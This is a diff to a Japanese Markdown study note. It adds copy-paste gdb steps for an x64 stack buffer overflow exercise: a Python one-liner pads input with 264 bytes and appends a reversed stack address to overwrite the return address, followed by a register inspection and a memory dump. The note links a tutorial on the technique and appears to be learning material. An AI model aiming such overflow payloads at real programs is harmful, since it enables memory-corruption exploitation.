@@ -42,6 +42,18 @@ EOF
 ```
 </div></details>
 
+<details><summary>【手順】 コピペ用</summary><div>
+
+```
+run $(python -c 'print("A" * 264 + "\x7f\xff\xff\xff\xdc\x90"[::-1])')
+run $(python -c 'print("A" * 264)')
+x/20xg $rsp
+0x7fffffffe190: 0x00007fffffffe388      0x00000002ffffe2e0
+
+7f ff ff ff e3 88
+```
+</div></details>
+
 
 [ももいろテクノロジー x64でスタックバッファオーバーフローをやってみる](http://inaz2.hatenablog.com/entry/2014/07/04/001851)
 
